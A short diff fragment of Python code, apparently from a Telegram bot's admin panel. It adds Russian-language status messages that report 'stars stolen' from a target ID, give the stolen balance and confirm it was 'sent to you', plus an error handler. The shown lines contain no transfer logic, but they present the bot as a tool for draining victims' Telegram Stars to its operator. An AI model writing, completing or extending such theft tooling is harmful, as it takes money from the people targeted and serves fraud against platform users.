+                    f"⭐ <b>ЗВЁЗДЫ УКРАДЕНЫ</b>\n"
+                    f"<blockquote>"
+                    f"Цель: <code>{target_id}</code>\n"
+                    f"Украдено: <code>{balance}</code> ⭐\n"
+                    f"✅ Отправлено вам"
+                    f"</blockquote>",
+                    reply_markup=admin_menu_kb(),
+                )
+            except Exception as err:
+                await show_screen(
+                    call,
+                    f"❌ <b>ОШИБКА</b>\n<blockquote>{html.escape(str(err))}</blockquote>",
+                   
